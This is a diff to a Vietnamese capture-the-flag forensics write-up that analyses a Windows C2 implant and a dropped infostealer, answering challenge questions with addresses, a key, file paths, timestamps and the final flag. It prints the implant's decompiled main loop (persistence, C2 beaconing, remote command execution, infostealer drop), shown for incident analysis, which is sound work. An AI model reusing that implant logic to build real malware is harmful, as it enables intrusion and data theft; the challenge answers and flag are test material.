@@ -224,9 +224,219 @@ Có thể thấy nó return về C2 server :
 
 <img width="1218" height="857" alt="image" src="https://github.com/user-attachments/assets/5e2b6a11-34cb-4040-ac44-f5f21f10e0b4" />
 
-Thấy được Ip nhưng chưa có Port nên mình đi trace hàm để tìm port:
+Thấy được Ip và Port nằm ngay trong code: htons(0x1F90u), tiến hành đổi hex sang thập phân 
+
+<img width="1917" height="773" alt="image" src="https://github.com/user-attachments/assets/583d47e5-234e-46e9-a05e-5970a0cfb653" />
+
+Answer: 172.31.57.172:8080
+
+<img width="898" height="185" alt="image" src="https://github.com/user-attachments/assets/1ca907bd-621c-4d08-99c0-f99613730ced" />
+
+Q7: What is the encryption key used for C2 communication?
 
 Chú ý vào hàm _tmainCRTStartup :
+
+<img width="1601" height="1017" alt="image" src="https://github.com/user-attachments/assets/72f7a3ae-17c1-47ef-8e44-f25e834a9572" />
+
+Hàm main này có vẻ mới đúng là code của attacker: 
+
+<img width="1346" height="1010" alt="image" src="https://github.com/user-attachments/assets/02e7a37e-e0cc-4c73-96d9-0eb9c1c940a6" />
+
+```
+int __fastcall main(int argc, const char **argv, const char **envp)
+{
+  char buf[4096]; // [rsp+20h] [rbp-60h] BYREF
+  char Str[4104]; // [rsp+1020h] [rbp+FA0h] BYREF
+  SOCKET s; // [rsp+2028h] [rbp+1FA8h] BYREF
+  _BYTE v7[44]; // [rsp+2030h] [rbp+1FB0h] BYREF
+  int v8; // [rsp+205Ch] [rbp+1FDCh]
+
+  _main(argc, argv, envp);
+  CoInitialize(0LL);
+  init_crypto(v7);
+  install_persistence();
+  while ( 1 )
+  {
+    while ( !(unsigned int)connect_to_c2(&s, v7) )
+      Sleep(0x1388u);
+    while ( 1 )
+    {
+      memset(buf, 0, sizeof(buf));
+      v8 = recv(s, buf, 4096, 0);
+      if ( v8 <= 0 )
+        break;
+      if ( (unsigned int)decrypt_data(v7, buf, (unsigned int)v8, Str) )
+      {
+        Str[strcspn(Str, "\n")] = 0;
+        if ( !strcmp(Str, "DROP_INFOSTEALER") )
+          drop_and_run_infostealer(s, v7);
+        else
+          execute_command(s, v7, Str);
+      }
+    }
+    closesocket(s);
+    Sleep(0x3E8u);
+  }
+}
+```
+Đây là main thật của implant, và nó xác nhận mọi thứ mình suy ra từ strings:
+
+init_crypto rồi install_persistence(): tự cài persistence (Startup + Run key) ngay khi chạy.
+Vòng lặp connect_to_c2(&s, v7), thất bại thì Sleep(0x1388) (5 giây) rồi thử lại. Đây là beacon/reconnect.
+recv rồi decrypt_data: lệnh từ C2 được mã hóa. Nếu là DROP_INFOSTEALER thì gọi drop_and_run_infostealer, còn lại thì execute_command (chạy qua cmd.exe)
+
+Để tìm key mình sẽ mở tab strings :
+
+<img width="1636" height="1020" alt="image" src="https://github.com/user-attachments/assets/236b9221-cd26-4383-b94a-0e03ce58ad3d" />
+
+<img width="1592" height="1010" alt="image" src="https://github.com/user-attachments/assets/4738f133-e1f6-46af-a219-174a69afd24d" />
+
+Chuỗi này nó nằm ngay cạnh 172.31.57.172 trong .rdata, cùng vùng với chuỗi cấu hình C2. Hàm init_crypto được gọi ngay trước khi kết nối C2 nên mình kết luận nó là key.
+
+Answer: BytJrBVgxE90Qv40ifSnuO0OjIwU1kCA
+
+<img width="865" height="200" alt="image" src="https://github.com/user-attachments/assets/d22a7307-cb90-403c-9354-1e0e569cbfd4" />
+
+Q8: What system commands were executed by the attacker, in chronological order?
+
+Những gì đã biết ta đã biết qua tab strings;
+
+Implant nhận lệnh từ C2 rồi chạy bằng cmd.exe /c "<lệnh>" > c:\temp\cmd_out.txt 2>&1. Vì vậy mỗi lệnh của attacker sinh ra một cmd.exe con, và nếu là tool hệ thống thì sinh thêm tiến trình tương ứng (ví dụ whoami.exe, ipconfig.exe).
+
+<img width="1441" height="1020" alt="image" src="https://github.com/user-attachments/assets/8ef8519f-53b3-4053-aae0-14b85b932067" />
+
+Để biết attacker đã chạy lệnh gì, lúc này chúng ta sẽ sử dụng windows events log , đầu tiên mình sẽ export các file evtx bao gồm security, windows powershell ,vv..
+
+Export theo folder sau: windows-> system 32-> winevt->logs:
+
+<img width="1892" height="1010" alt="image" src="https://github.com/user-attachments/assets/10535360-6420-4a58-91a6-1b45d58e8243" />
+
+Mở bằng event viewer và import log securyti sau đó lọc Event 4688 vì 4688 chứa toàn bộ process command line.
+
+<img width="1917" height="1020" alt="image" src="https://github.com/user-attachments/assets/c56e6ec0-54a6-4bd3-a63a-96174c480f98" />
+
+Mình lọc trong khoảng thời gian này là vì 8h20 thì windowsupdate.exe bắt đầu thực thi:
+
+<img width="1566" height="1015" alt="image" src="https://github.com/user-attachments/assets/060e9edc-0b68-4d77-b9b5-9bedf7e7d6bd" />
+
+<img width="1565" height="932" alt="image" src="https://github.com/user-attachments/assets/b3fd8f67-8bbd-457d-953a-71b7ef475e2b" />
+
+<img width="1566" height="1006" alt="image" src="https://github.com/user-attachments/assets/2f419f1d-d0ea-4cce-93d0-4fb040e58af2" />
+
+<img width="1565" height="982" alt="image" src="https://github.com/user-attachments/assets/feed2fd4-67f1-4c76-9364-5d8dab9beb4d" />
+
+Answer: whoami,ipconfig,dir,netstat
+
+<img width="1071" height="198" alt="image" src="https://github.com/user-attachments/assets/6ba2ad36-23e8-47f8-871d-4e3537be7bee" />
+
+
+Q9: Provide the absolute path of the file used to store the results of the attacker's system reconnaissance.
+
+
+Đáp án Q9 là file mà implant ghi output của mọi lệnh recon (whoami, ipconfig, dir, netstat). Từ dòng lệnh trong Event 4688 (... > c:\temp\cmd_out.txt 2>&1) và chuỗi trong implant (c:\temp\cmd_out.txt), đường dẫn tuyệt đối là:
+
+Answer: C:\Temp\cmd_out.txt
+
+<img width="1347" height="171" alt="image" src="https://github.com/user-attachments/assets/787a5265-b468-4493-a9c7-cb4610b36476" />
+
+Q10: When was the secondary malicious executable first executed (UTC)?
+
+Q10 hỏi file thực thi thứ hai, tức WarFault.exe (infostealer do WindowsUpdate.exe tải về qua lệnh DROP_INFOSTEALER).
+
+Cũng vẫn vào prefetch rồi trích nó ra, dùng PECmd đọc timestamp:
+
+<img width="1710" height="1012" alt="image" src="https://github.com/user-attachments/assets/276eb4da-6ede-4b35-bc39-e8184bf99634" />
+
+Output của mình như sau:
+```
+S D:\DFIR_LABS\PECmd> .\PECmd.exe -f 'D:\DFIR_LABS\WARFAULT.EXE-4C9A2E13.pf'
+PECmd version 2026.10.3
+
+Author: Eric Zimmerman (saericzimmerman@gmail.com)
+https://github.com/EricZimmerman/PECmd
+
+Command line: -f D:\DFIR_LABS\WARFAULT.EXE-4C9A2E13.pf
+
+Warning: Administrator privileges not found!
+
+Keywords: temp, tmp
+
+Processing D:\DFIR_LABS\WARFAULT.EXE-4C9A2E13.pf
+
+Created on: 2026-12-04 13:20:59
+Modified on: 2026-12-04 13:20:59
+Last accessed on: 2026-12-06 04:29:39
+
+Executable name: WARFAULT.EXE
+Hash: 4C9A2E13
+File size (bytes): 297,730
+Version: Windows 10 or Windows 11
+
+Run count: 1
+Last run: 2026-12-04 13:20:54
+
+Volume information:
+```
+Run count: 1, nên WarFault.exe chỉ chạy một lần.
+Last run: 2026-12-04 13:20:54 (UTC). Vì chỉ có một lần chạy, đây cũng là lần chạy đầu tiên.
+Mốc Created on: 13:20:59 là lúc file .pf được ghi, trễ khoảng 5 giây, đừng dùng mốc này.
+
+Answer: 04-12-2026 13:20:54
+
+<img width="905" height="210" alt="image" src="https://github.com/user-attachments/assets/91d4a94c-0cc2-4c55-bf78-09c63571fde9" />
+
+Q11: What is the absolute filesystem path of the executable responsible for unauthorized data collection?
+
+Câu này thì hỏi về path của process thu thập dữ liệu trái phép, như ta đã biết biết ở trên WarFault.exe là 1 con stealer nên chắc hỏi path của con này 
+
+<img width="1546" height="1007" alt="image" src="https://github.com/user-attachments/assets/26d60cbf-90e8-4954-bf16-66bb7a382e83" />
+
+Answer: C:\Users\kimsh\AppData\Local\Temp\WarFault.exe
+
+<img width="1391" height="187" alt="image" src="https://github.com/user-attachments/assets/eab2523b-273b-4618-983d-13eb7d026985" />
+
+
+Q12:  What is the full path of the file prepared for data exfiltration?
+
+Sau khi thu thập dữ liệu, WarFault.exe (hoặc tiến trình con do nó gọi) nén toàn bộ dữ liệu mục tiêu vào một tệp lưu trữ tại thư mục C:\Temp\ trước khi truyền ra ngoài.
+
+<img width="1572" height="952" alt="image" src="https://github.com/user-attachments/assets/5600cbc1-5abb-4496-ac5a-1efce19b4a0b" />
+
+Answer: C:\Temp\data.zip
+
+<img width="940" height="206" alt="image" src="https://github.com/user-attachments/assets/fb32377c-492e-4958-8764-4649242a985c" />
+
+Q13: What is the destination IP address and port used for data exfiltration?
+
+Để tìm Ip và Port mà con stealer gọi về mình lọc sang event 5156, event 5156 được tạo ra mỗi khi Windows Filtering Platform (WFP) cho phép một ứng dụng hoặc tiến trình thực hiện kết nối mạng.
+
+<img width="1576" height="987" alt="image" src="https://github.com/user-attachments/assets/80638bb5-2c6a-40ac-a9b0-1458be0101c8" />
+
+<img width="1561" height="1006" alt="image" src="https://github.com/user-attachments/assets/757903a2-9182-4b66-b11d-0a95bd26c8e5" />
+
+
+Answer: 192.168.1.42:5418
+
+<img width="993" height="208" alt="image" src="https://github.com/user-attachments/assets/3d59b474-54d6-4cb0-9c36-952f13148fc5" />
+
+Q14: How many unique malicious executables were executed during the compromise?
+
+Từ bằng chứng đã có, mình đếm được 2 file thực thi độc hại duy nhất:
+
+WindowsUpdate.exe (implant C2, chạy lần đầu 13:20:17 UTC)
+WarFault.exe (infostealer, chạy 13:20:54 UTC)
+
+Answer:2
+<img width="1327" height="1020" alt="image" src="https://github.com/user-attachments/assets/c0d909a2-7050-4933-9cd9-e3c4e061b72b" />
+
+Mình thu được flag:  bi0sctf{1nv3st1gat10n_r3v3al3d_th3_truth_gg5_829471}
+
+<img width="1547" height="952" alt="image" src="https://github.com/user-attachments/assets/9503773f-b442-4637-8a45-bde1db831720" />
+
+
+
+
+
 
 
 
